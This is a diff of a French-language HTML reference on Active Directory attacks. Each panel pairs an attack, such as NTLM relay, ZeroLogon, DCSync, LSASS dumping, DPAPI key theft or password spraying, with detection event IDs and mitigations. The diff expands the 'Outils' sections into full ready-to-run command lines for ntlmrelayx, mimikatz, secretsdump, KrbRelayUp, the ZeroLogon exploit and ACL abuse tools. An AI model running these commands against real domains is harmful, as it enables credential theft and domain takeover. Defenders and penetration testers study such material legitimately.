+      <div class="ad-point">Impacket ≥ 0.13 : <code>ntlmrelayx.py --remove-sign-seal</code> ; le correctif de juin 2025 impose la signature côté client — il casse la chaîne, d&rsquo;où l&rsquo;étape refusée du schéma. Prérequis : savoir écrire dans ADIDNS (compte machine ou utilisateur).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-drop-the-mic" aria-label="Drop the MIC" data-panneau="drop-the-mic">
       <h2>Drop the MIC</h2>
@@ -1210,7 +1235,8 @@
       <div class="ad-point">Sessions NTLM sans MIC dans les journaux.</div>
       <div class="ad-point"><strong>Parade</strong> : mises à jour de juin 2019, signature LDAP.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ntlmrelayx.py --remove-mic</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py --remove-mic -t ldap://dc01.domaine.lab --escalate-user utilisateur</code> — le MIC retiré, l&rsquo;authentification relayée passe malgré la protection CVE-2019-1040 ; déclencher avec <code>mitm6 -d domaine.lab</code> ou PetitPotam.</div>
+      <div class="ad-point">La variante Drop-the-MIC 2 (CVE-2019-1166) : <code>ntlmrelayx.py --remove-mic</code> accepte aussi les relais depuis des comptes protégés par la signature NTLM ; à réserver aux DC sans le correctif de mai 2019.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-relais-exchange" aria-label="Relais NTLM vers Exchange" data-panneau="relais-exchange">
       <h2>Relais NTLM vers Exchange</h2>
@@ -1228,7 +1254,9 @@
       <div class="ad-point"><strong>Butin</strong> : la boîte de la victime ; avec un admin Exchange, la console d&rsquo;administration — donc Tier 0.</div>
       <div class="ad-point">Même liste de parades qu&rsquo;ESC8, appliquée à Exchange : TLS + EPA partout.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ntlmrelayx.py -t https://exchange.domaine.lab/EWS/Exchange.asmx --no-smb-server</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py -t https://exchange01.domaine.lab/EWS/Exchange.asmx --no-smb-server -smb2support</code> — relaie un utilisateur (mitm6, <code>printerbug.py</code>, lien WebDAV) vers EWS : accès à sa boîte ; <code>--keep-relaying</code> pour plusieurs sessions.</div>
+      <div class="ad-point">Déclenchement serveur : <code>privexchange.py -ah hote-attaquant.domaine.lab exchange01.domaine.lab -u utilisateur -d domaine.lab</code> — mais le compte machine d&rsquo;Exchange vaut mieux relayé vers LDAP (<code>-t ldap://dc01.domaine.lab --escalate-user</code>, fiches PrivExchange et relais LDAP).</div>
+      <div class="ad-point">Après un relais gardé (<code>-socks</code>), <code>impacket-exchanger</code> (Impacket) parle EWS avec la session relayée.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-krbrelayup" aria-label="KrbRelayUp" data-panneau="krbrelayup">
       <h2>KrbRelayUp</h2>
@@ -1250,8 +1278,8 @@
       <div class="ad-point"><strong>4662</strong> : écriture de <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> sur le poste, peu après.</div>
       <div class="ad-point"><strong>Parade</strong> : correctif de mai 2022, LDAP signing et channel binding appliqués, WebDAV désactivé si inutile.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>KrbRelayUp.exe relay -Domain domaine.local -CreateNewComputerAccount</code> puis <code>KrbRelayUp.exe spawn -Method RBCD -Domain ...</code>.</div>
-      <div class="ad-point">Variantes : relais vers ADCS (modèle vulnérable) ou vers LDAP sans signing.</div>
+      <div class="ad-point"><code>KrbRelayUp.exe relay -d domaine.lab -cn PC-ATTAQUANT$ -c -cp 'MotDePasse1!' -m rbcd</code> — relais de l&rsquo;authentification Kerberos de la machine vers LDAP : <code>-c</code> crée le compte machine, <code>-m shadowcred</code> pour des Shadow Credentials, <code>-ca &lt;CA&gt; -cet &lt;modèle&gt;</code> pour ADCS.</div>
+      <div class="ad-point"><code>KrbRelayUp.exe spawn -d domaine.lab -cn PC-ATTAQUANT$ -cp 'MotDePasse1!' -i Administrateur</code> — S4U vers soi-même, puis service local en SYSTEM ; <code>KrbRelayUp.exe full -d domaine.lab -c</code> enchaîne relais et spawn.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-empoisonnement-llmnr" aria-label="LLMNR, NBT-NS &amp; mDNS" data-panneau="empoisonnement-llmnr">
       <h2>LLMNR, NBT-NS &amp; mDNS</h2>
@@ -1272,7 +1300,7 @@
       <div class="ad-point"><strong>4776</strong> (validation NTLM) depuis un hôte inattendu ; outils de détection d&rsquo;empoisonnement (Répondeur suspect, réponses multiples au même nom).</div>
       <div class="ad-point"><strong>Parade</strong> : désactiver LLMNR et NBT-NS par GPO, bloquer mDNS à la frontière, mots de passe solides.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>responder -I eth0</code> — récolte les NetNTLMv2 ; <code>-wd</code> sert en plus un WPAD.</div>
+      <div class="ad-point"><code>responder -I eth0</code> — récolte les NetNTLMv2 (<code>-wd</code> sert en plus un WPAD, <code>-F</code> force l&rsquo;authentification WPAD, <code>-P</code> force NTLM) ; quand <code>ntlmrelayx.py</code> sert SMB et HTTP, désactiver <code>SMB</code> et <code>HTTP</code> dans <code>Responder.conf</code>.</div>
       <div class="ad-point"><code>inveigh</code> côté Windows.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-mitm6" aria-label="mitm6" data-panneau="mitm6">
@@ -1295,7 +1323,7 @@
       <div class="ad-point"><strong>Parade</strong> : « DHCPv6 Guard » sur les commutateurs, IPv6 désactivé s&rsquo;il n&rsquo;est pas utilisé, WPAD désactivé.</div>
       <h3>Outils</h3>
       <div class="ad-point"><code>mitm6 -d domaine.lab</code></div>
-      <div class="ad-point"><code>ntlmrelayx.py -6 -t ldaps://dc01.domaine.lab -wh wpad.domaine.lab</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py -6 -t ldaps://dc01.domaine.lab,ldaps://dc02.domaine.lab -wh wpad.domaine.lab --delegate-access</code> — un DC par relais ; par défaut ntlmrelayx crée un compte admin du domaine et pose des ACL (<code>--no-da --no-acl</code> pour s&rsquo;en priver), <code>--delegate-access</code> pose un RBCD sur chaque machine relayée (fiche RBCD).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-adidns" aria-label="ADIDNS" data-panneau="adidns">
       <h2>ADIDNS</h2>
@@ -1317,8 +1345,9 @@
       <div class="ad-point"><strong>5136</strong> sur des objets <code>dNSNode</code> — notamment la création du joker <code>*</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : durcir les droits sur la zone, conserver la liste de blocage globale, surveiller le joker.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>dnstool.py -u domaine\utilisateur -p mdp --record '*' --action add --data hôte-attaquant dc01.domaine.lab -r</code></div>
-      <div class="ad-point">PowerMad pour les variantes</div>
+      <div class="ad-point"><code>python3 dnstool.py -u 'DOMAINE\utilisateur' -p motdepasse dc01.domaine.lab -a add -r '*' -d 10.0.0.50</code> (dirkjanm/krbrelayx) — enregistrement joker <code>*</code> vers l&rsquo;attaquant ; <code>-a query -r '*'</code> vérifie, <code>-a remove</code> efface, <code>--ttl 180</code> pour l&rsquo;expiration, <code>-k</code> pour Kerberos.</div>
+      <div class="ad-point">PowerMad : <code>New-ADIDNSNode -Node * -Data 192.168.0.1 -Tombstone</code> puis <code>Grant-ADIDNSPermission -Node * -Principal 'authenticated users'</code> ; <code>Invoke-DNSUpdate -DNSType A -DNSName www -DNSData 10.0.0.50</code> pour une mise à jour dynamique signée.</div>
+      <div class="ad-point">Combiné à <code>mitm6</code> ou à un nom <code>wpad</code> : les clients résolvent par ADIDNS avant le DNS externe — <code>responder</code> et <code>ntlmrelayx</code> voient passer les authentifications.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-wpad" aria-label="WPAD" data-panneau="wpad">
       <h2>WPAD</h2>
@@ -1362,8 +1391,8 @@
       <div class="ad-point">Requêtes de réplication DRSUAPI vers un DC depuis un poste ordinaire.</div>
       <div class="ad-point"><strong>Parade</strong> : auditer les deux droits de réplication (BloodHound), retirer ceux des comptes de service, activer les détections de Defender for Identity.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Impacket <strong>secretsdump</strong> avec l&rsquo;option <code>-just-dc</code> : on passe le compte, son mot de passe ou son hash, et l&rsquo;adresse du DC.</div>
-      <div class="ad-point">mimikatz <code>lsadump::dcsync /domain:domaine.lab /user:krbtgt</code></div>
+      <div class="ad-point"><code>impacket-secretsdump -just-dc -hashes :&lt;hash&gt; domaine.lab/administrateur@<span class="ad-a"></span>10.0.0.10</code> — le mot de passe à la place de <code>-hashes</code>, <code>-just-dc-user krbtgt</code> pour un seul compte, <code>-user-status</code> pour voir les comptes désactivés ; <code>-k -no-pass</code> avec un ccache.</div>
+      <div class="ad-point">mimikatz <code>lsadump::dcsync /domain:domaine.lab /dc:dc01.domaine.lab /user:krbtgt /all</code> — <code>/user:administrateur</code> pour un compte précis, <code>/csv</code> pour exporter ; la clé obtenue sert au Golden Ticket.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-ntdsdit" aria-label="Extraction de ntds.dit" data-panneau="ntdsdit">
       <h2>Extraction de ntds.dit</h2>
@@ -1385,8 +1414,9 @@
       <div class="ad-point"><code>ntdsutil</code> en mode IFM hors usage légitime de sauvegarde.</div>
       <div class="ad-point"><strong>Parade</strong> : restreindre l&rsquo;accès aux DC et aux sauvegardes, traiter les serveurs de sauvegarde comme Tier 0.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ntdsutil &quot;ac i ntds&quot; &quot;ifm&quot; &quot;create full&quot; q q</code></div>
-      <div class="ad-point"><code>impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL</code></div>
+      <div class="ad-point"><code>ntdsutil &quot;ac i ntds&quot; &quot;ifm&quot; &quot;create full C:\extract&quot; q q</code> — crée <code>ntds.dit</code> et <code>SYSTEM</code> avec les clés de registre ; à lancer en tant que SYSTEM ou admin sur le DC.</div>
+      <div class="ad-point"><code>esentutl /y /vss C:\Windows\NTDS\ntds.dit /d C:\extract\ntds.dit</code> — copie par VSS, sans verrou (copier aussi <code>SYSTEM</code> via <code>reg save HKLM\SYSTEM</code>).</div>
+      <div class="ad-point"><code>impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL</code> — hors ligne, tous les hash du domaine ; <code>-just-dc-ntlm</code> pour un fichier hashcat.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-zerologon" aria-label="ZeroLogon" data-panneau="zerologon">
       <h2>ZeroLogon</h2>
@@ -1411,8 +1441,8 @@
       <div class="ad-point"><strong>5805 et 5827–5831</strong> : échecs de canal sécurisé Netlogon après le vidage du mot de passe.</div>
       <div class="ad-point"><strong>Parade</strong> : correctif d&rsquo;août 2020 puis mode d&rsquo;application (enforcement) de Netlogon en février 2021.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>zerologon.py DC01 IP_DC</code> (PoC Secura) puis <code>secretsdump.py -no-pass -just-dc domaine/DC01$</code>.</div>
-      <div class="ad-point">Réparation : <code>reset-zerologon</code> du PoC, ou réinitialisation du mot de passe machine du DC depuis un second DC.</div>
+      <div class="ad-point"><code>python3 cve-2020-1472-exploit.py 10.0.0.10 DC01</code> — le mot de passe du compte machine du DC devient vide (dépôt dirkjanm/CVE-2020-1472) ; puis <code>impacket-secretsdump -no-pass -just-dc 'domaine.lab/DC01$@<span class="ad-a"></span>10.0.0.10'</code>.</div>
+      <div class="ad-point"><strong>Restaurer obligatoirement</strong> (sinon le DC ne réplique plus) : <code>impacket-secretsdump -hashes :&lt;hash_admin&gt; domaine.lab/administrateur@<span class="ad-a"></span>10.0.0.10</code> rend le mot de passe machine en hexadécimal dans les secrets locaux, puis <code>python3 restorepassword.py 'domaine.lab/DC01$@<span class="ad-a"></span>dc01.domaine.lab' -target-ip 10.0.0.10 -hexpass &lt;hex&gt;</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-rodc" aria-label="RODC — le DC en lecture seule" data-panneau="rodc">
       <h2>RODC — le DC en lecture seule</h2>
@@ -1437,8 +1467,9 @@
       <div class="ad-point">Usage de VSS ou ntdsutil sur un serveur qui n&rsquo;en a jamais l&rsquo;usage.</div>
       <div class="ad-point"><strong>Parade</strong> : liste « Refusés » de la réplication à jour, admins locaux du RODC restreints (LAPS), supervision du site.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>secretsdump.py -use-vss domaine/rodc01$@IP_RODC</code> — base et secrets locaux.</div>
-      <div class="ad-point"><code>ntdsutil</code> en local, ou mimikatz <code>lsadump::dcsync /dc:RODC01</code> pour un compte précis.</div>
+      <div class="ad-point">Avec un admin local du RODC : <code>impacket-secretsdump -use-vss domaine.lab/administrateur:motdepasse@<span class="ad-a"></span>10.0.0.20</code> — base locale partielle : hash de <code>krbtgt_&lt;numéro&gt;</code> et des comptes cachés sur le site (<code>*-cached.txt</code> pour les mots de passe en cache).</div>
+      <div class="ad-point">Le compte de clé numérotée se repère par <code>Get-ADUser -Filter 'sAMAccountName -like &quot;krbtgt_*&quot;'</code> ; son hash est dans la base extraite.</div>
+      <div class="ad-point">Forge : <code>impacket-ticketer -domain domaine.lab -domain-sid S-1-5-21-… -aesKey &lt;clé_krbtgt_numérotée&gt; utilisateur</code> — accepté pour les seuls comptes dont le mot de passe est caché sur ce RODC.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-gpp-cpassword" aria-label="GPP cpassword" data-panneau="gpp-cpassword">
       <h2>GPP cpassword</h2>
@@ -1459,8 +1490,8 @@
       <div class="ad-point">Lire tous les <code>*.xml</code> de SYSVOL et chercher <code>cpassword</code> (script d&rsquo;audit, Get-GPPPassword).</div>
       <div class="ad-point"><strong>Parade</strong> : supprimer les fichiers GPP concernés, changer les mots de passe exposés, vérifier les autres partages de GPO.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PowerSploit <strong>Get-GPPPassword</strong></div>
-      <div class="ad-point"><code>gpp-decrypt &lt;valeur-cpassword&gt;</code></div>
+      <div class="ad-point"><code>impacket-getGPPPassword domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.10</code> — parcourt <code>SYSVOL</code> et déchiffre chaque <code>cpassword</code> ; <code>Get-GPPPassword</code> (PowerSploit) côté Windows ; avec NetExec, <code>gpp_password</code> est un module : <code>nxc smb 10.0.0.10 -u utilisateur -p motdepasse -M gpp_password</code>.</div>
+      <div class="ad-point">Une valeur isolée : <code>gpp-decrypt &lt;cpassword&gt;</code> (Kali) — l&rsquo;AES-256 de Microsoft est publique, tout est cassable hors ligne.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-laps" aria-label="LAPS" data-panneau="laps">
       <h2>LAPS</h2>
@@ -1482,8 +1513,9 @@
       <div class="ad-point">Journal <code>Microsoft-Windows-LAPS/Operational</code> côté postes.</div>
       <div class="ad-point"><strong>Parade</strong> : Windows LAPS avec droits précis, rotation activée, audit des lectures.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><strong>LAPSToolkit</strong> : <code>Find-LAPSDelegatedGroups</code>, <code>Get-LAPSComputers</code></div>
-      <div class="ad-point">PowerView <code>Get-DomainObject -Identity poste01 -Properties ms-Mcs-AdmPwd</code></div>
+      <div class="ad-point"><code>impacket-getLAPSPassword domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.10</code> — tous les <code>ms-Mcs-AdmPwd</code> lisibles (<code>-computer pc01</code> pour un seul) ; <code>nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --laps</code> en équivalent.</div>
+      <div class="ad-point">Côté Windows : LAPSToolkit <code>Find-LAPSDelegatedGroups</code>, <code>Find-AdmPwdExtendedRights</code>, <code>Get-LAPSComputers</code> ; PowerView <code>Get-DomainObject -Identity poste01 -Properties ms-Mcs-AdmPwd</code>.</div>
+      <div class="ad-point">Windows LAPS (nouvelle génération) : <code>Get-LapsADPassword -Identity PC01 -AsPlainText</code> avec le module <code>Laps</code> — les mots de passe en clair ne sortent que pour les comptes autorisés.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-gmsa" aria-label="gMSA" data-panneau="gmsa">
       <h2>gMSA</h2>
@@ -1505,8 +1537,9 @@
       <div class="ad-point"><strong>5136</strong> sur <code>msDS-GroupMSAMembership</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : restreindre qui peut lire, auditer les droits sur les gMSA, mots de passe rotés automatiquement (par défaut).</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>gMSADumper.py -d domaine.lab -u utilisateur -p motdepasse -l dc01.domaine.lab</code></div>
-      <div class="ad-point">PowerView <code>Get-DomainGMSA</code></div>
+      <div class="ad-point"><code>gMSADumper.py -d domaine.lab -u utilisateur -p motdepasse -l dc01.domaine.lab</code> — lit <code>msDS-ManagedPassword</code> des gMSA lisibles et calcule leur hash NT ; <code>nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --gmsa</code> en équivalent.</div>
+      <div class="ad-point">Côté Windows : <code>Get-ADServiceAccount -Identity svc-web -Properties msDS-ManagedPassword | Select-Object -ExpandProperty msDS-ManagedPassword | Set-Content -Encoding Byte svc-web.bin</code> (module ActiveDirectory ; PowerView n&rsquo;a pas de fonction gMSA), puis conversion du blob en hash NT avec le KDF de gMSADumper.</div>
+      <div class="ad-point">Utiliser le hash : <code>impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur -dc-ip 10.0.0.10 domaine.lab/svc-web$ -hashes :&lt;hash&gt;</code> si la gMSA est en délégation, ou <code>impacket-getTGT domaine.lab/svc-web$ -hashes :&lt;hash&gt;</code> pour un TGT.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dpapi-backup" aria-label="Clé de sauvegarde DPAPI" data-panneau="dpapi-backup">
       <h2>Clé de sauvegarde DPAPI</h2>
@@ -1528,8 +1561,9 @@
       <div class="ad-point">Trafic SMB massif vers les profils utilisateurs depuis un poste d&rsquo;admin.</div>
       <div class="ad-point"><strong>Parade</strong> : limiter les sessions DA (workstation attack inverse), Credential Guard, LAPS pour les comptes locaux.</div>
       <h3>Outils</h3>
-      <div class="ad-point">mimikatz <code>lsadump::backupkeys /server:DC01 /system</code>.</div>
-      <div class="ad-point"><code>DonPAPI</code> ou <code>SharpDPAPI triage</code> après récupération de la clé.</div>
+      <div class="ad-point">Sur un DC en SYSTEM : mimikatz <code>lsadump::backupkeys /export</code> — les <code>.pvk</code> (clés de sauvegarde DPAPI du domaine) tombent ; à distance avec un admin du domaine : <code>SharpDPAPI.exe backupkey /server:dc01.domaine.lab /nowrap</code>.</div>
+      <div class="ad-point">Déchiffrer : <code>SharpDPAPI.exe machinetriage /pvk:key.pvk</code> sur un poste, ou <code>SharpDPAPI.exe triage /rpc</code> pour aller chercher les maîtres sur le DC sans la clé ; depuis Linux, <code>donpapi collect -u administrateur -p motdepasse -d domaine.lab -t ALL --fetch-pvk</code> collecte secrets et maîtres DPAPI.</div>
+      <div class="ad-point">Plus fin : <code>SharpDPAPI.exe masterkeys /pvk:key.pvk</code>, puis <code>credentials /pvk:key.pvk</code>, <code>vaults /pvk:key.pvk</code>, <code>rdg /unprotect</code>, <code>keepass</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-lsass" aria-label="Dump de LSASS" data-panneau="lsass">
       <h2>Dump de LSASS</h2>
@@ -1551,9 +1585,9 @@
       <div class="ad-point">Fichiers <code>.dmp</code> inattendus sur disque.</div>
       <div class="ad-point"><strong>Parade</strong> : LSASS en PPL (RunAsPPL), Credential Guard, WDigest désactivé, admins locaux restreints (LAPS).</div>
       <h3>Outils</h3>
-      <div class="ad-point">mimikatz <code>sekurlsa::logonpasswords</code></div>
-      <div class="ad-point"><code>procdump -ma lsass.exe lsass.dmp</code> puis <code>pypykatz lsa minidump lsass.dmp</code></div>
-      <div class="ad-point"><code>rundll32 comsvcs.dll, MiniDump &lt;pid&gt; dump.dmp full</code></div>
+      <div class="ad-point">mimikatz <code>sekurlsa::logonpasswords</code> — en SYSTEM (<code>token::elevate</code> sinon) ; <code>sekurlsa::ekeys</code> pour les clés Kerberos, <code>sekurlsa::dpapi</code> pour les maîtres, <code>lsadump::secrets</code> pour les secrets LSA.</div>
+      <div class="ad-point"><code>procdump -accepteula -ma lsass.exe lsass.dmp</code> puis <code>pypykatz lsa minidump lsass.dmp</code> — le dump se fait sur un autre poste ; <code>nanodump</code> (syscalls directs) contre les EDR.</div>
+      <div class="ad-point"><code>rundll32 comsvcs.dll, MiniDump &lt;pid&gt; lsass.dmp full</code> — en SYSTEM ; à distance, <code>nxc smb 10.0.0.20 -u administrateur -H &lt;hash&gt; --lsa</code> (LSA et SAM seulement).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-token-impersonation" aria-label="Impersonation de token" data-panneau="token-impersonation">
       <h2>Impersonation de token</h2>
@@ -1575,7 +1609,7 @@
       <div class="ad-point">Créations de processus sous une identité différente du service initiateur.</div>
       <div class="ad-point"><strong>Parade</strong> : retirer les privilèges inutiles, séparer les serveurs, Protected Users.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Incognito (Metasploit), mimikatz <code>token::elevate</code></div>
+      <div class="ad-point">Incognito (Metasploit : <code>use incognito</code>, <code>list_tokens -u</code>, <code>impersonate_token 'DOMAINE\\administrateur'</code>) ; mimikatz <code>token::whoami</code> puis <code>token::elevate /domainadmin</code> (ou <code>/system</code>, <code>/id:0x3e7</code>, <code>/user:</code>) — tout processus lancé depuis cette instance tourne sous le token volé.</div>
       <div class="ad-point">SharpImpersonation</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-ticket-export" aria-label="Export de tickets Kerberos" data-panneau="ticket-export">
@@ -1599,7 +1633,7 @@
       <h3>Outils</h3>
       <div class="ad-point"><code>Rubeus triage</code> puis <code>Rubeus dump /luid:0x… /nowrap</code></div>
       <div class="ad-point">mimikatz <code>kerberos::list /export</code></div>
-      <div class="ad-point"><code>ticket_converter</code> pour convertir <code>.kirbi</code> en <code>.ccache</code></div>
+      <div class="ad-point"><code>impacket-ticketConverter ticket.kirbi ticket.ccache</code> (ou <code>ticket_converter.py</code>), dans les deux sens ; puis <code>export KRB5CCNAME=ticket.ccache</code> ou <code>Rubeus ptt /ticket:ticket.kirbi</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-password-spraying" aria-label="Password spraying" data-panneau="password-spraying">
       <h2>Password spraying</h2>
@@ -1620,9 +1654,9 @@
       <div class="ad-point"><strong>4771</strong> / <strong>4625</strong> en rafale sur beaucoup de comptes, depuis peu de sources, avec le même statut de pré-authentification.</div>
       <div class="ad-point"><strong>Parade</strong> : MFA, listes de mots interdits (Azure AD Password Protection), verrouillage intelligent, surveillance des 4771 par source.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>kerbrute passwordspray -d domaine.lab liste-comptes.txt MotDePasse1</code></div>
-      <div class="ad-point"><code>DomainPasswordSpray.ps1</code></div>
-      <div class="ad-point"><code>spray.sh</code> — gère les délais anti-verrouillage</div>
+      <div class="ad-point"><code>kerbrute passwordspray -d domaine.lab --dc 10.0.0.10 liste-comptes.txt MotDePasse1</code> — pré-auth Kerberos : aucun échec de mot de passe (4625), mais des 4768 avec etype 0x17.</div>
+      <div class="ad-point"><code>Get-DomainUserList -Domain domaine.lab -RemoveDisabled -RemovePotentialLockouts | Out-File -Encoding ascii utilisateurs.txt</code> puis <code>Invoke-DomainPasswordSpray -UserList utilisateurs.txt -Domain domaine.lab -Password 'MotDePasse1!' -OutFile succes.txt</code> (dafthack/DomainPasswordSpray).</div>
+      <div class="ad-point">Politique d&rsquo;abord : <code>nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --pass-pol</code> (seuil et durée de verrouillage), puis espacer les rafales d&rsquo;un cran.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dcc2" aria-label="Identifiants en cache (DCC2)" data-panneau="dcc2">
       <h2>Identifiants en cache (DCC2)</h2>
@@ -1644,7 +1678,7 @@
       <div class="ad-point"><strong>Parade</strong> : <code>CachedLogonsCount</code> à 1 ou 2, Credential Guard, mots de passe longs pour les nomades.</div>
       <h3>Outils</h3>
       <div class="ad-point"><code>secretsdump.py -system system.save -security security.save LOCAL</code>.</div>
-      <div class="ad-point">mimikatz <code>lsadump::cache</code> ; <code>hashcat -m 2100 dcc2.txt dico.txt</code>.</div>
+      <div class="ad-point">Les hash DCC2 sortent du dump dans <code>*.cached.txt</code> ; <code>hashcat -m 2100 dcc2.txt dico.txt -r rules/best64.rule</code>. Sur le poste en SYSTEM : mimikatz <code>lsadump::cache</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-secrets-locaux" aria-label="Secrets des postes et scripts" data-panneau="secrets-locaux">
       <h2>Secrets des postes et scripts</h2>
@@ -1666,7 +1700,7 @@
       <div class="ad-point">Détecter la lecture en masse des partages (4663 en rafale depuis un même poste).</div>
       <div class="ad-point"><strong>Parade</strong> : LAPS (admin local unique par poste), purge des scripts historiques, Credential Guard pour AutoLogon.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Snaffler</code>, <code>winPEAS</code>, <code>Seatbelt</code> pour la collecte.</div>
+      <div class="ad-point"><code>winPEAS.exe</code> et <code>Seatbelt.exe -group=all</code> pour la collecte locale, <code>Snaffler.exe -s -d domaine.lab</code> sur les partages, <code>donpapi collect -u utilisateur -p motdepasse -d domaine.lab -t ALL</code> pour les secrets DPAPI à distance.</div>
       <div class="ad-point">Historique PowerShell : <code>ConsoleHost_history.txt</code> dans <code>%APPDATA%\Microsoft\Windows\PowerShell\PSReadLine</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-partages" aria-label="Chasse aux partages" data-panneau="partages">
@@ -1689,8 +1723,8 @@
       <div class="ad-point">Inventaire des ACL de partages : qui peut lire quoi, et pourquoi.</div>
       <div class="ad-point"><strong>Parade</strong> : ACL de partages revues, secrets déplacés dans un gestionnaire, purge des scripts historiques.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Snaffler.exe -s -d domaine.local</code> — cherche les secrets dans les partages accessibles.</div>
-      <div class="ad-point"><code>crackmapexec smb IP --shares</code> pour l&rsquo;énumération, <code>net share</code> en local.</div>
+      <div class="ad-point"><code>Snaffler.exe -s -d domaine.lab -o C:\temp\snaffler.log -v info</code> (lancé avec un compte du domaine) cherche les secrets dans les partages accessibles ; <code>Snaffler.exe -s -i \\srv01.domaine.lab\partage</code> pour un partage précis, <code>-n hotes.txt</code> pour une liste de serveurs.</div>
+      <div class="ad-point"><code>nxc smb 10.0.0.0/24 -u utilisateur -p motdepasse --shares</code> liste les partages accessibles ; PowerView <code>Find-DomainShare -CheckShareAccess</code> ne garde que ceux où l&rsquo;on peut lire ; <code>net view \\srv01 /all</code> en local.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-groupe" aria-label="GenericAll sur un groupe" data-panneau="genericall-groupe">
       <h2>GenericAll sur un groupe</h2>
@@ -1713,7 +1747,7 @@
       <div class="ad-point"><strong>Parade</strong> : auditer qui peut écrire sur les groupes sensibles (BloodHound), surveiller les ajouts, AdminSDHolder les protège déjà.</div>
       <h3>Outils</h3>
       <div class="ad-point"><code>net group &quot;Domain Admins&quot; utilisateur /add /domain</code></div>
-      <div class="ad-point">PowerView <code>Add-DomainGroupMember -Identity &quot;Domain Admins&quot; -Members utilisateur</code></div>
+      <div class="ad-point">PowerView <code>Add-DomainGroupMember -Identity 'Domain Admins' -Members utilisateur -Verbose</code> ; BloodyAD <code>bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp add groupMember 'Domain Admins' utilisateur</code> (LDAPS requis si le canal doit être signé).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-droits-ordinateur" aria-label="Droits d&#39;écriture sur un ordinateur" data-panneau="droits-ordinateur">
       <h2>Droits d&#39;écriture sur un ordinateur</h2>
@@ -1735,9 +1769,9 @@
       <div class="ad-point">Inventorier les droits d&rsquo;écriture sur les objets ordinateurs (BloodHound).</div>
       <div class="ad-point"><strong>Parade</strong> : restreindre ces droits, <code>MachineAccountQuota</code> à 0, surveiller les deux attributs.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-rbcd</code> — écriture du RBCD</div>
-      <div class="ad-point"><code>pywhisker</code> — écriture de Shadow Credentials</div>
-      <div class="ad-point">BloodHound pour repérer les droits</div>
+      <div class="ad-point">RBCD (droit d&rsquo;écriture sur <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code>) : <code>impacket-rbcd -action write -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -dc-ip 10.0.0.10 domaine.lab/utilisateur:motdepasse</code>, puis <code>impacket-getST</code> comme dans la fiche RBCD ; BloodyAD <code>add rbcd SRV01 PC-MALVEILLANT$</code>.</div>
+      <div class="ad-point">Shadow Credentials (droit d&rsquo;écriture sur <code>msDS-KeyCredentialLink</code>) : <code>pywhisker.py -d domaine.lab -u utilisateur -p motdepasse --target 'SRV01$' --action add --filename srv01</code>, ou <code>Whisker.exe add /target:SRV01$ /domain:domaine.lab /dc:dc01.domaine.lab /path:C:\temp\srv01.pfx /password:'MotDePasse1!'</code>.</div>
+      <div class="ad-point">BloodHound (SharpHound) repère les arêtes <code>GenericAll</code>, <code>WriteProperty</code>, <code>Owns</code> et <code>WriteDacl</code> vers l&rsquo;objet machine ; <code>GenericAll</code> ouvre en plus <code>bloodyAD … add rbcd</code>, <code>add shadowCredentials</code>, <code>set password</code> sur le compte machine.</div>
     </article>
